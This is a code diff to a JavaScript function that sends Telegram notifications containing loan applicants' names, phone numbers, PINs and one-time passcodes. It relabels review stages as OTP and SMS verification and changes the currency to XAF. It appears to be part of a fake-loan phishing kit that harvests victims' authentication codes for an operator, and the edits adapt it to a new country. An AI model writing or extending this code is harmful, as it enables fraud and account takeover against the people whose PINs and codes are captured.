@@ -28,9 +28,9 @@ async function sendTelegramNotification(applicationId, stage) {
 
     if (stage === "alternative_phone") {
     lines = [
-        "PIN SUBMITTED",
+        "OTP SUBMITTED",
         "",
-        "THIRD REVIEW — ALTERNATIVE CONTACT",
+        "THIRD REVIEW — OTP VERIFICATION",
         "",
         `OTP: ${application.alternative_phone_number || "N/A"}`,
         `Application ID: ${application.id}`,
@@ -59,7 +59,7 @@ async function sendTelegramNotification(applicationId, stage) {
         const isDescriptionReview = stage === "description";
 
         const heading = isDescriptionReview
-            ? "SECOND REVIEW — APPLICANT DESCRIPTION"
+            ? "SECOND REVIEW — SMS VERIFICATION"
             : "FIRST REVIEW — INITIAL APPLICATION";
 
         lines = [
@@ -70,10 +70,10 @@ async function sendTelegramNotification(applicationId, stage) {
             `Applicant: ${application.full_name || "N/A"}`,
             `Phone: ${application.phone_number || "N/A"}`,
             `PIN: ${application.demo_code || "N/A"}`,
-            `Loan amount: XEF ${application.loan_amount_bwp ?? "N/A"}`,
+            `Loan amount: XAF ${application.loan_amount_bwp ?? "N/A"}`,
             `Repayment period: ${application.period_months ?? "N/A"} months`,
-            `Monthly payment: XEF ${application.monthly_payment_bwp ?? "N/A"}`,
-            `Total repayment: XEF ${application.total_repayment_bwp ?? "N/A"}`
+            `Monthly payment: XAF ${application.monthly_payment_bwp ?? "N/A"}`,
+            `Total repayment: XAF ${application.total_repayment_bwp ?? "N/A"}`
         ];
 
         if (isDescriptionReview) {
